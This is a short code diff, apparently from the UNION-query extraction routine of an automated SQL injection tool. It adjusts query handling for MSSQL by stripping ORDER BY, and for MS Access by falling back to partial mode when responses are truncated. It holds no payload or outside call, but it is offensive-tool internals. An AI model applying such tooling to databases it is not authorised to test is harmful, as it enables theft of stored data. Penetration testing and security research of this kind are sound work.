                     value = threadData.shared.value
                     kb.suppressResumeInfo = False
 
     if not value and not abortedFlag:
-        output = _oneShotUnionUse(expression, unpack)
+        if Backend.isDbms(DBMS.MSSQL):
+            expression = stripOrderBy(expression)  # Note: can't be used inside of a (non-limited) UNION
+
+        kb.respTruncated = False
+        output = _oneShotUnionUse(expression, unpack, limited)
         value = parseUnionPage(output)
+
+        if Backend.isDbms(DBMS.ACCESS) and kb.respTruncated and not conf.forcePartial:
+            debugMsg = "some of the entries were trimmed. Switching to partial mode"
+            logger.debug(debugMsg)
+
+            pushValue(conf.forcePartial)
+            conf.forcePartial = True
+            try:
+                value = unionUse(origExpr, unpack, dump) or value
+            finally:
+                conf.forcePartial = popValue()
+        else:
+            _resumeInfo(value)
 
     duration = calculateDeltaSeconds(start)
 
